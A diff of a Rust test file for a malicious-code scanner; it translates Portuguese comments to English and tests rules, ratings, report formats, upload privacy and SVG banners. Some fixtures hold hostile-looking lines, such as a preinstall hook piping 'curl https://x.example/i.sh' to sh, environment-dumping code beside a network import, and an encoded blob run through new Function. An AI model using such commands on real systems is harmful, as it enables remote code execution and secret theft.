@@ -1,4 +1,4 @@
-//! Testes do catálogo de regras, das notas, dos formatos de saída e do envio.
+//! Tests for the rule catalog, the ratings, the output formats and the upload.
 
 use std::collections::HashSet;
 
@@ -11,26 +11,28 @@ fn ids(file: &str, text: &str) -> Vec<&'static str> {
     analyze_texts(&[(file, text)]).findings.iter().map(|f| f.rule).collect()
 }
 
-/// Cada caso: (arquivo, código que deve disparar a regra, código parecido que não deve).
+/// Each case: (file, code that must trigger the rule, similar code that must not).
 fn check(rule: &str, file: &str, positive: &str, negative: &str) {
     let got = ids(file, positive);
-    assert!(got.contains(&rule), "{rule} deveria disparar em {file}: {positive:?} (achados: {got:?})");
+    assert!(got.contains(&rule), "{rule} should trigger on {file}: {positive:?} (findings: {got:?})");
     let got = ids(file, negative);
-    assert!(!got.contains(&rule), "{rule} não deveria disparar em {file}: {negative:?}");
+    assert!(!got.contains(&rule), "{rule} should not trigger on {file}: {negative:?}");
 }
 
 #[test]
 fn catalog_is_complete_and_compiles() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     assert_eq!(rules::RULES.len(), 84);
     let unique: HashSet<&str> = rules::RULES.iter().map(|r| r.id).collect();
-    assert_eq!(unique.len(), 84, "ids repetidos no catálogo");
-    // todas as expressões compilam
+    assert_eq!(unique.len(), 84, "duplicate ids in the catalog");
+    // every expression compiles
     assert_eq!(rules::compiled().len(), 84);
     for r in rules::RULES {
-        assert!(rules::TYPE_ORDER.contains(&r.kind), "{}: tipo {}", r.id, r.kind);
-        assert!(rules::SEV_ORDER.contains(&r.sev), "{}: gravidade {}", r.id, r.sev);
+        assert!(rules::TYPE_ORDER.contains(&r.kind), "{}: type {}", r.id, r.kind);
+        assert!(rules::SEV_ORDER.contains(&r.sev), "{}: severity {}", r.id, r.sev);
         assert!(!r.title.is_empty() && !r.why.is_empty() && !r.langs.is_empty());
-        assert!(r.re.is_some() || r.func.is_some() || r.file || r.combo, "{} sem forma de detecção", r.id);
+        assert!(r.re.is_some() || r.func.is_some() || r.file || r.combo, "{} has no detection method", r.id);
     }
     let count = |k: &str| rules::RULES.iter().filter(|r| r.kind == k).count();
     assert_eq!((count("suspeita"), count("vuln"), count("hotspot"), count("bug"), count("smell")), (43, 7, 11, 10, 13));
@@ -47,17 +49,17 @@ fn lookaround_prefilter_is_a_superset() {
     assert_eq!(strip(r"a[(?=]b(?=c(d)[)]e)f"), "a[(?=]bf");
     assert_eq!(strip(r"^(\w+)=\1$"), r"^(\w+)=(?:.*)$");
     assert_eq!(strip(r"\(?=x"), r"\(?=x");
-    // todas as regras com lookaround ganham um filtro que compila
+    // every rule with lookaround gets a prefilter that compiles
     let mut fancy = 0;
     for r in rules::compiled() {
         for m in [&r.re, &r.not].into_iter().flatten() {
             if let rules::Matcher::Fancy { pre, .. } = m {
                 fancy += 1;
-                assert!(pre.is_some(), "{}: filtro rápido não compilou", r.def.id);
+                assert!(pre.is_some(), "{}: prefilter did not compile", r.def.id);
             }
         }
     }
-    assert!((10..=30).contains(&fancy), "{fancy} expressões com lookaround");
+    assert!((10..=30).contains(&fancy), "{fancy} expressions with lookaround");
 }
 
 #[test]
@@ -101,7 +103,9 @@ fn network_download() {
 
 #[test]
 fn hidden_addresses() {
-    // "https://evil.example.com/x" em base64
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
+    // "https://evil.example.com/x" in base64
     check("S030", "src/a.js", r#"const u = "aHR0cHM6Ly9ldmlsLmV4YW1wbGUuY29tL3g=";"#, r#"const u = "dGV4dG8gcXVhbHF1ZXIgc2VtIGVuZGVyZWNv";"#);
     check("S030", "src/a.js", r#"const u = 'ht' + 'tp' + '://x';"#, r#"const u = 'a' + 'b';"#);
     check("S030", "src/a.py", r#"u = "moc.elpmaxe.live//:sptth""#, r#"u = "exemplo de texto comum""#);
@@ -137,39 +141,39 @@ fn fingerprint_needs_several_signals_and_network() {
 
 #[test]
 fn install_hooks_and_combos() {
-    // gancho de instalação que chama script com rede: S060 no manifesto, S061 no script
+    // install hook that calls a script using the network: S060 on the manifest, S061 on the script
     let pkg = r#"{ "name": "x", "scripts": { "postinstall": "node scripts/setup.js" } }"#;
     let setup = "const https = require('https');\nhttps.get('https://example.org/a');\n";
     let r = analyze_texts(&[("package.json", pkg), ("scripts/setup.js", setup)]);
     let rules_hit: Vec<_> = r.findings.iter().map(|f| (f.rule, f.file.as_str(), f.severity)).collect();
     assert!(rules_hit.contains(&("S060", "package.json", "major")), "{rules_hit:?}");
     assert!(rules_hit.contains(&("S061", "scripts/setup.js", "critical")), "{rules_hit:?}");
-    // capacidade comum (S021, info) vira "alta" dentro de script de instalação
+    // an ordinary capability (S021, info) becomes "major" inside an install script
     assert!(rules_hit.contains(&("S021", "scripts/setup.js", "major")), "{rules_hit:?}");
     assert_eq!(r.install_files, vec!["scripts/setup.js"]);
     assert_eq!(r.ratings.suspicion, 'D');
 
-    // o mesmo script, sem gancho de instalação, é só informativo (e cai um nível por estar em scripts/)
+    // the same script, without an install hook, is informational only (and drops one level for being in scripts/)
     let r = analyze_texts(&[("package.json", r#"{ "name": "x", "scripts": { "test": "node t.js" } }"#), ("scripts/setup.js", setup)]);
     assert!(!r.findings.iter().any(|f| f.rule == "S060" || f.rule == "S061"));
     assert_eq!(r.ratings.suspicion, 'A');
 
-    // comando perigoso direto no gancho
+    // dangerous command directly in the hook
     let r = analyze_texts(&[("package.json", r#"{ "scripts": { "preinstall": "curl https://x.example/i.sh | sh" } }"#)]);
     let got: Vec<_> = r.findings.iter().map(|f| f.rule).collect();
     assert!(got.contains(&"S060") && got.contains(&"S061") && got.contains(&"S020"), "{got:?}");
 
-    // segredos + rede no mesmo arquivo
+    // secrets + network in the same file
     let leak = "const https = require('https');\nconst all = JSON.stringify(process.env);\n";
     assert!(ids("src/leak.js", leak).contains(&"S080"));
     assert!(!ids("src/ok.js", "const all = JSON.stringify(process.env);\n").contains(&"S080"));
 
-    // bloco codificado + eval
+    // encoded blob + eval
     let blob = format!("const data = \"{}\";\nconst f = new Function(decode(data));\n", "QUJD".repeat(400));
     assert!(ids("src/blob.js", &blob).contains(&"S081"));
     assert!(!ids("src/blob.js", &format!("const data = \"{}\";\n", "QUJD".repeat(400))).contains(&"S081"));
 
-    // build.rs com comando do sistema roda ao compilar
+    // a build.rs with a system command runs at build time
     let r = analyze_texts(&[("Cargo.toml", "[package]\nname=\"x\"\n"), ("build.rs", "fn main() { std::process::Command::new(\"git\").status().ok(); }\n")]);
     let got: Vec<_> = r.findings.iter().map(|f| f.rule).collect();
     assert!(got.contains(&"S061") && got.contains(&"S060"), "{got:?}");
@@ -188,11 +192,13 @@ fn persistence_evasion_sabotage_mining() {
 
 #[test]
 fn hardcoded_secrets() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     let key = format!("const k = \"{}{}\";", "AKIA", "ABCDEFGHIJKLMNOP");
     check("V001", "src/a.js", &key, "const k = process.env.AWS_KEY;");
     let pass = format!("{} = \"{}\"", "password", "S3nh4-Mu1t0-F0rt3");
     check("V002", "src/a.py", &pass, "password = os.environ['DB_PASSWORD']");
-    // o segredo não é copiado para o relatório
+    // the secret is not copied into the report
     let r = analyze_texts(&[("src/a.js", &key), ("src/b.py", &pass)]);
     for f in r.findings.iter().filter(|f| f.rule == "V001" || f.rule == "V002") {
         assert!(f.snippet.contains("[oculto]"), "{}", f.snippet);
@@ -245,30 +251,30 @@ fn smells() {
     check("C006", "src/a.py", "def f(a, b, c, d, e, f, g, h, i):", "def f(a, b, c):");
     check("C007", "src/a.js", "/* eslint-disable */", "// regra respeitada");
     check("C008", "src/a.ts", "function f(x: any) {}", "function f(x: string) {}");
-    // C008 só vale para TypeScript
+    // C008 applies to TypeScript only
     assert!(!ids("src/a.js", "const o = { kind: any };").contains(&"C008"));
 }
 
 #[test]
 fn whole_file_rules() {
-    // C011: aninhamento profundo
+    // C011: deep nesting
     let deep = format!("function f() {}\n  go();\n{}\n", "{ if (a) ".repeat(8), "}".repeat(8));
     assert!(ids("src/deep.js", &deep).contains(&"C011"));
     assert!(!ids("src/flat.js", "function f() {\n  if (a) { go(); }\n}\n").contains(&"C011"));
-    // C012: arquivo longo
+    // C012: long file
     let long: String = (0..1600).map(|i| format!("let v{i} = {i};\n")).collect();
     assert!(ids("src/long.js", &long).contains(&"C012"));
-    // C010: complexidade alta
+    // C010: high complexity
     let complex: String = (0..260).map(|i| format!("if (x > {i}) y += {i};\n")).collect();
     assert!(ids("src/complex.js", &complex).contains(&"C010"));
-    // C013: várias linhas longas
+    // C013: several long lines
     let wide: String = (0..5).map(|i| format!("const s{i} = [{}];\n", "123456, ".repeat(45))).collect();
     assert!(ids("src/wide.js", &wide).contains(&"C013"));
-    // C014: duplicação entre arquivos
+    // C014: duplication across files
     let block: String = (0..60).map(|i| format!("    total_geral += calcular_item({i}, tabela);\n")).collect();
     let r = analyze_texts(&[("src/one.py", &block), ("src/two.py", &block)]);
     assert!(r.findings.iter().any(|f| f.rule == "C014" && f.file == "src/two.py"));
-    assert!(r.metrics.duplication > 30.0, "duplicação {}", r.metrics.duplication);
+    assert!(r.metrics.duplication > 30.0, "duplication {}", r.metrics.duplication);
     let r = analyze_texts(&[("src/one.py", &block)]);
     assert!(!r.findings.iter().any(|f| f.rule == "C014"));
 }
@@ -282,7 +288,7 @@ fn comments_are_ignored_unless_the_rule_keeps_them() {
 
 #[test]
 fn test_and_example_paths_are_downgraded() {
-    // suspeita cai um nível; bugs e smells não são avaliados em testes
+    // suspicion drops one level; bugs and smells are not evaluated in tests
     let code = "if (x === NaN) return;\nfetch(\"http://45.33.12.9:8080/c\");\n";
     let prod = analyze_texts(&[("src/a.js", code)]);
     let test = analyze_texts(&[("tests/a.js", code)]);
@@ -297,6 +303,8 @@ fn test_and_example_paths_are_downgraded() {
 
 #[test]
 fn ratings_follow_the_worst_finding() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     let clean = analyze_texts(&[("src/a.py", "def soma(a, b):\n    return a + b\n")]);
     let r = &clean.ratings;
     assert_eq!((r.suspicion, r.security, r.reliability, r.maintainability), ('A', 'A', 'A', 'A'));
@@ -310,7 +318,7 @@ fn ratings_follow_the_worst_finding() {
     assert_eq!(analyze_texts(&[("src/a.py", "data = pickle.loads(b)")]).ratings.security, 'D');
     assert_eq!(analyze_texts(&[("src/a.js", "if (x === NaN) y();")]).ratings.reliability, 'C');
     assert_eq!(analyze_texts(&[("src/a.js", "throw 'x';")]).ratings.reliability, 'B');
-    // ponto sensível não mexe nas notas
+    // a hotspot does not affect the ratings
     let h = analyze_texts(&[("src/a.py", "h = hashlib.md5(d)")]);
     assert_eq!((h.ratings.security, h.ratings.reliability), ('A', 'A'));
 
@@ -319,7 +327,7 @@ fn ratings_follow_the_worst_finding() {
     let m = rules::maintainability_grade;
     assert_eq!((m(0.0), m(0.05), m(0.051), m(0.1), m(0.2), m(0.5), m(0.51)), ('A', 'A', 'B', 'B', 'C', 'D', 'E'));
 
-    // dívida: 10 arquivos pequenos, cada um com um "var" (5 min) e um TODO (10 min)
+    // debt: 10 small files, each with a "var" (5 min) and a TODO (10 min)
     let files: Vec<(String, String)> = (0..10).map(|i| (format!("src/f{i}.js"), "// TODO: x\nvar a = 1;\nlet b = 2;\nlet c = 3;\n".to_string())).collect();
     let refs: Vec<(&str, &str)> = files.iter().map(|(a, b)| (a.as_str(), b.as_str())).collect();
     let r = analyze_texts(&refs);
@@ -340,7 +348,7 @@ fn metrics_and_counts() {
     assert_eq!(m.lines, 10);
     assert_eq!(m.code_lines, 9);
     assert_eq!(m.functions, 2);
-    assert_eq!(m.complexity, 4); // if, &&, ternário, for
+    assert_eq!(m.complexity, 4); // if, &&, ternary, for
     assert_eq!(m.complexity_per_function, 3.0);
     assert_eq!(m.languages.get("JavaScript"), Some(&6));
     assert_eq!(m.languages.get("Python"), Some(&3));
@@ -367,7 +375,7 @@ fn binaries_are_reported() {
     assert!(!crate::analyze::is_binary_magic(b"#!/b"));
 }
 
-// ---------- relatório, portões e envio ----------
+// ---------- report, gates and upload ----------
 
 fn sample_report() -> Report {
     let secret = format!("const k = \"{}{}\";\n", "AKIA", "ABCDEFGHIJKLMNOP");
@@ -414,7 +422,7 @@ fn sample_report() -> Report {
     }
 }
 
-/// Junta todas as chaves de um JSON, em qualquer nível.
+/// Collects every key of a JSON value, at any depth.
 fn all_keys(v: &serde_json::Value, out: &mut HashSet<String>) {
     match v {
         serde_json::Value::Object(m) => {
@@ -431,7 +439,7 @@ fn all_keys(v: &serde_json::Value, out: &mut HashSet<String>) {
 #[test]
 fn upload_payload_follows_the_contract_and_has_no_code() {
     let r = sample_report();
-    assert!(r.findings.iter().any(|f| !f.snippet.is_empty()), "o relatório local tem trechos");
+    assert!(r.findings.iter().any(|f| !f.snippet.is_empty()), "the local report has snippets");
 
     let (payload, dropped) = upload::build_payload(&r, false);
     assert_eq!(dropped, 0);
@@ -441,7 +449,7 @@ fn upload_payload_follows_the_contract_and_has_no_code() {
         ["schema", "project", "scanner", "scannedAt", "durationMs", "ratings", "metrics", "counts", "rules", "findings", "dependencies"].into();
     assert_eq!(top, expected);
     assert_eq!(v["schema"], "molosk.scan/1");
-    assert!(v["findings"].is_null(), "sem --with-locations, findings é null");
+    assert!(v["findings"].is_null(), "without --with-locations, findings is null");
     let keys = |x: &serde_json::Value| -> HashSet<String> { x.as_object().unwrap().keys().cloned().collect() };
     let set = |a: &[&str]| -> HashSet<String> { a.iter().map(|s| s.to_string()).collect() };
     assert_eq!(keys(&v["project"]), set(&["name", "repoUrl", "branch", "commit"]));
@@ -455,24 +463,24 @@ fn upload_payload_follows_the_contract_and_has_no_code() {
         assert_eq!(keys(rule), set(&["id", "type", "severity", "count", "files"]));
     }
     let deps = v["dependencies"].as_array().unwrap();
-    assert_eq!(deps.len(), 2, "dependência local (caminho) não é enviada");
+    assert_eq!(deps.len(), 2, "a local (path) dependency is not uploaded");
     for d in deps {
         assert_eq!(keys(d), set(&["eco", "name", "version", "scope", "direct", "manifest"]));
     }
     assert_eq!(v["ratings"]["security"], "E");
 
-    // nada de trecho, conteúdo, pasta local ou detalhes de vulnerabilidade
+    // no snippet, content, local folder or vulnerability details
     let mut seen = HashSet::new();
     all_keys(&v, &mut seen);
     for forbidden in ["snippet", "detail", "content", "source", "code", "text", "root", "title", "vulns", "summary", "declared"] {
-        assert!(!seen.contains(forbidden), "campo proibido no envio: {forbidden}");
+        assert!(!seen.contains(forbidden), "forbidden field in the upload: {forbidden}");
     }
     let body = serde_json::to_string(&payload).unwrap();
     for leaked in ["SEGREDO_UNICO_DO_TESTE", "AKIA", "process.env", "require(", "/tmp/demo"] {
-        assert!(!body.contains(leaked), "conteúdo de arquivo no envio: {leaked}");
+        assert!(!body.contains(leaked), "file content in the upload: {leaked}");
     }
 
-    // com --with-locations: só regra, arquivo e linha
+    // with --with-locations: only rule, file and line
     let (payload, _) = upload::build_payload(&r, true);
     let v = serde_json::to_value(&payload).unwrap();
     let findings = v["findings"].as_array().unwrap();
@@ -503,11 +511,13 @@ fn token_format() {
 
 #[test]
 fn gates() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     let r = sample_report();
     assert!(!report::evaluate_gate(&r, None, None).failed);
     let g = report::evaluate_gate(&r, Some("blocker"), None);
     assert!(g.failed && g.reasons.len() == 1, "{:?}", g.reasons);
-    // nota de segurança é E: reprova com limite D, C...; confiabilidade é C
+    // the security rating is E: fails with limit D, C...; reliability is C
     assert!(report::evaluate_gate(&r, None, Some('E')).failed);
     let reasons = report::evaluate_gate(&r, None, Some('C')).reasons.join(" | ");
     for needle in ["segurança é E", "confiabilidade é C"] {
@@ -529,10 +539,10 @@ fn sarif_is_well_formed() {
     assert_eq!(run["tool"]["driver"]["name"], "Molosk Scanner");
     let rules_arr = run["tool"]["driver"]["rules"].as_array().unwrap();
     let results = run["results"].as_array().unwrap();
-    assert_eq!(results.len(), r.findings.len() + 1, "achados + 1 vulnerabilidade de dependência");
+    assert_eq!(results.len(), r.findings.len() + 1, "findings + 1 dependency vulnerability");
     for res in results {
         let idx = res["ruleIndex"].as_u64().unwrap() as usize;
-        assert_eq!(rules_arr[idx]["id"], res["ruleId"], "ruleIndex aponta para a regra certa");
+        assert_eq!(rules_arr[idx]["id"], res["ruleId"], "ruleIndex points to the right rule");
         assert!(["error", "warning", "note"].contains(&res["level"].as_str().unwrap()));
         assert!(!res["message"]["text"].as_str().unwrap().is_empty());
         let loc = &res["locations"][0]["physicalLocation"];
@@ -541,28 +551,30 @@ fn sarif_is_well_formed() {
         assert!(!uri.starts_with('/') && !uri.contains('\\'));
     }
     assert!(results.iter().any(|x| x["ruleId"] == "D001" && x["message"]["text"].as_str().unwrap().contains("CVE-2021-23337")));
-    // SARIF não leva trechos de código
+    // SARIF carries no code snippets
     assert!(!serde_json::to_string(&s).unwrap().contains("SEGREDO_UNICO_DO_TESTE"));
 }
 
 #[test]
 fn text_html_and_json_reports_render() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     let mut r = sample_report();
     r.gate = report::evaluate_gate(&r, Some("critical"), None);
     let text = report::text::render(&r, &report::text::Style { color: false });
     for needle in ["NOTAS", "MÉTRICAS", "ACHADOS", "DEPENDÊNCIAS", "VEREDITO", "src/keys.js:1", "CVE-2021-23337", "corrigida em 4.17.21", "privada", "REPROVADO"] {
-        assert!(text.contains(needle), "faltou {needle:?} no relatório de texto:\n{text}");
+        assert!(text.contains(needle), "missing {needle:?} in the text report:\n{text}");
     }
-    assert!(!text.contains('\x1b'), "sem cores quando não é terminal");
+    assert!(!text.contains('\x1b'), "no colors when not a terminal");
     assert!(report::text::render(&r, &report::text::Style { color: true }).contains("\x1b["));
 
     let html = report::html::render(&r);
     assert!(html.starts_with("<!DOCTYPE html>") && html.trim_end().ends_with("</html>"));
     assert!(html.contains("CVE-2021-23337") && html.contains("src/keys.js"));
     for external in ["<link ", "src=\"http", "@import", "url(http"] {
-        assert!(!html.contains(external), "o HTML precisa ser autocontido: {external}");
+        assert!(!html.contains(external), "the HTML must be self-contained: {external}");
     }
-    assert!(html.contains("require(&#39;https&#39;)"), "trechos são escapados");
+    assert!(html.contains("require(&#39;https&#39;)"), "snippets are escaped");
 
     let v: serde_json::Value = serde_json::from_str(&r.to_json()).unwrap();
     assert_eq!(v["schema"], "molosk.report/1");
@@ -572,8 +584,8 @@ fn text_html_and_json_reports_render() {
     assert!(report::text::render_rules(&report::text::Style { color: false }).contains("S001"));
 }
 
-/// Espelha a validação do ingest na API (molosk-api, IngestValidator): nomes de
-/// campo proibidos em qualquer nível, formatos e limites.
+/// Mirrors the API's ingest validation (molosk-api, IngestValidator): forbidden
+/// field names at any depth, formats and limits.
 #[test]
 fn payload_passes_api_ingest_validation() {
     fn forbidden(key: &str) -> bool {
@@ -585,16 +597,16 @@ fn payload_passes_api_ingest_validation() {
         KEYS.contains(&k.as_str()) || ["snippet", "sourcecode", "filecontent"].iter().any(|f| k.contains(f))
     }
     fn walk(v: &serde_json::Value, path: &str, depth: usize) {
-        assert!(depth <= 8, "níveis demais em {path}");
+        assert!(depth <= 8, "too many levels in {path}");
         match v {
             serde_json::Value::Object(m) => {
                 for (k, v) in m {
-                    assert!(path == "metrics.languages" || !forbidden(k), "campo proibido: {path}.{k}");
+                    assert!(path == "metrics.languages" || !forbidden(k), "forbidden field: {path}.{k}");
                     walk(v, &if path.is_empty() { k.clone() } else { format!("{path}.{k}") }, depth + 1);
                 }
             }
             serde_json::Value::Array(a) => a.iter().for_each(|i| walk(i, path, depth + 1)),
-            serde_json::Value::String(s) => assert!(!s.chars().any(char::is_control), "caractere de controle em {path}"),
+            serde_json::Value::String(s) => assert!(!s.chars().any(char::is_control), "control character in {path}"),
             _ => {}
         }
     }
@@ -641,7 +653,7 @@ fn payload_passes_api_ingest_validation() {
     assert!((0.0..=100.0).contains(&d));
 }
 
-// ---------- banners e README ----------
+// ---------- banners and README ----------
 
 fn banner_report(project: &str) -> serde_json::Value {
     serde_json::json!({
@@ -676,14 +688,16 @@ fn banner_data_comes_only_from_report_numbers() {
     assert_eq!((d.vulns, d.vuln_severities), (4, [1, 3, 0, 0]));
     assert_eq!((d.date.as_str(), d.version.as_str(), d.code_lines), ("2026-03-04", "9.8.7", 12345));
     assert_eq!(Data::from_report(&banner_report("loja"), false).unwrap().date, "");
-    // outro esquema não é aceito
+    // another schema is not accepted
     assert!(Data::from_report(&serde_json::json!({ "schema": "outro/1" }), true).is_err());
 }
 
 #[test]
 fn banners_are_self_contained_svg_in_every_model_and_theme() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     use crate::banner::{render, Data, MODELS};
-    // o idioma do processo não é trocado aqui (os testes rodam juntos): en e es são conferidos em tests/cli.rs
+    // the process language is not switched here (the tests run together): en and es are checked in tests/cli.rs
     let d = Data::from_report(&banner_report("loja <b>&\"x\""), true).unwrap();
     {
         for model in MODELS {
@@ -691,28 +705,28 @@ fn banners_are_self_contained_svg_in_every_model_and_theme() {
                 let svg = render(model, &d, light);
                 let ctx = format!("{} light={light}", model.name());
                 assert!(svg.starts_with("<svg xmlns=\"http://www.w3.org/2000/svg\"") && svg.trim_end().ends_with("</svg>"), "{ctx}");
-                // nada que o GitHub ou o Azure Repos barrem, e nada buscado de fora
+                // nothing that GitHub or Azure Repos block, and nothing fetched from outside
                 for banned in ["<script", "foreignObject", "<style", "href", "@import", "url(http", "<image", "javascript:", "onload"] {
-                    assert!(!svg.contains(banned), "{ctx}: contém {banned}");
+                    assert!(!svg.contains(banned), "{ctx}: contains {banned}");
                 }
-                assert_eq!(svg.matches("http").count(), 1, "{ctx}: só o namespace do SVG pode ter endereço");
+                assert_eq!(svg.matches("http").count(), 1, "{ctx}: only the SVG namespace may contain a URL");
                 assert_eq!(svg.matches("<text").count(), svg.matches("</text>").count(), "{ctx}");
                 assert_eq!(svg.matches("<g ").count() + svg.matches("<g>").count(), svg.matches("</g>").count(), "{ctx}");
                 assert!(svg.contains("role=\"img\"") && svg.contains("<title>"), "{ctx}");
-                // o nome do projeto entra escapado
+                // the project name goes in escaped
                 assert!(svg.contains("loja &lt;b&gt;&amp;&quot;x&quot;") && !svg.contains("<b>"), "{ctx}");
                 assert!(!svg.contains("NaN") && !svg.contains("inf"), "{ctx}");
             }
         }
-        // tema claro e escuro têm cores diferentes
+        // light and dark themes have different colors
         assert_ne!(render(MODELS[0], &d, false), render(MODELS[0], &d, true));
     }
     let summary = render(crate::banner::Model::Summary, &d, false);
     assert!(summary.contains("04/03/2026") && summary.contains("scanner v9.8.7") && summary.contains("12.345"));
-    // sem a data, o mesmo resultado dá sempre o mesmo arquivo
+    // without the date, the same result always yields the same file
     let undated = Data::from_report(&banner_report("loja"), false).unwrap();
     assert!(!render(crate::banner::Model::Summary, &undated, false).contains("2026"));
-    // análise sem código ou sem dependências não inventa número
+    // a scan without code or without dependencies does not make up numbers
     let mut partial = banner_report("loja");
     partial["codeAnalyzed"] = false.into();
     partial["vulnerabilities"]["checked"] = false.into();
@@ -734,12 +748,14 @@ fn banner_models_and_themes_are_parsed() {
     assert!(Theme::parse("rosa").is_err());
     assert_eq!(crate::banner::file_name(Model::Hero, false), "molosk-hero.svg");
     assert_eq!(crate::banner::file_name(Model::Hero, true), "molosk-hero-light.svg");
-    // nomes estáveis: fazem parte da linha de comando e dos arquivos
+    // stable names: they are part of the command line and of the file names
     assert_eq!(crate::banner::model_names(), "hero, summary, grade, ratings, vulns, libs, code");
 }
 
 #[test]
 fn readme_block_is_created_replaced_and_idempotent() {
+    // this test asserts the pt-BR texts
+    crate::i18n::set_for_test(crate::i18n::Lang::PtBr);
     use crate::banner::Model;
     use crate::readme::{apply, block, END, START};
     let one = block(".molosk/banners", &[(Model::Summary, true, false), (Model::Vulns, true, false)], None);
@@ -749,31 +765,31 @@ fn readme_block_is_created_replaced_and_idempotent() {
     assert!(two.contains(r#"<source media="(prefers-color-scheme: light)" srcset="docs/b/molosk-hero-light.svg">"#));
     assert!(two.contains(r#"<a href="https://app.molosk.com/painel?a=1&amp;b=2">"#) && two.contains(r#"width="49%""#));
 
-    // arquivo vazio: título com o nome do projeto e o bloco
+    // empty file: heading with the project name, then the block
     assert_eq!(apply("", &one, "loja").unwrap(), format!("# loja\n\n{one}\n"));
-    // depois do título, sem mexer no resto
+    // after the heading, without touching the rest
     let readme = "# Loja\n\nTexto da loja.\n\n## Uso\n\n```sh\nmake\n```\n";
     let first = apply(readme, &one, "loja").unwrap();
     assert_eq!(first, format!("# Loja\n\n{one}\n\nTexto da loja.\n\n## Uso\n\n```sh\nmake\n```\n"));
-    // rodar de novo não muda nada
+    // running again changes nothing
     assert_eq!(apply(&first, &one, "loja").unwrap(), first);
-    // outro conjunto de banners troca só o bloco
+    // another set of banners replaces only the block
     let second = apply(&first, &two, "loja").unwrap();
     assert_eq!(second, first.replace(&one, &two));
     assert_eq!(second.matches(START).count(), 1);
-    // sem título no começo: o bloco vai para o topo
+    // no heading at the start: the block goes to the top
     assert_eq!(apply("Texto.\n", &one, "loja").unwrap(), format!("{one}\n\nTexto.\n"));
-    // título sublinhado (setext)
+    // underlined heading (setext)
     assert_eq!(apply("Loja\n====\n\nTexto.\n", &one, "loja").unwrap(), format!("Loja\n====\n\n{one}\n\nTexto.\n"));
-    // quebras de linha do Windows e BOM são mantidos
+    // Windows line endings and the BOM are preserved
     let crlf = apply("\u{feff}# Loja\r\n\r\nTexto.\r\n", &one, "loja").unwrap();
     assert!(crlf.starts_with("\u{feff}# Loja\r\n\r\n<!-- molosk:start -->\r\n") && crlf.ends_with("<!-- molosk:end -->\r\n\r\nTexto.\r\n"));
     assert!(!crlf.replace("\r\n", "").contains('\n'));
     assert_eq!(apply(&crlf, &one, "loja").unwrap(), crlf);
-    // o que o usuário escreveu em volta dos marcadores fica
+    // what the user wrote around the markers stays
     let custom = format!("# Loja\n\nAntes\n{START}\nvelho\n{END}\nDepois\n");
     assert_eq!(apply(&custom, &one, "loja").unwrap(), format!("# Loja\n\nAntes\n{one}\nDepois\n"));
-    // marcadores quebrados: erro, sem adivinhar
+    // broken markers: error, no guessing
     for broken in [format!("{START}\nsem fim\n"), format!("{END}\n{START}\n"), format!("{START}\n{START}\n{END}\n"), format!("{START}\n{END}\n{END}\n")] {
         assert!(apply(&broken, &one, "loja").is_err(), "{broken:?}");
     }
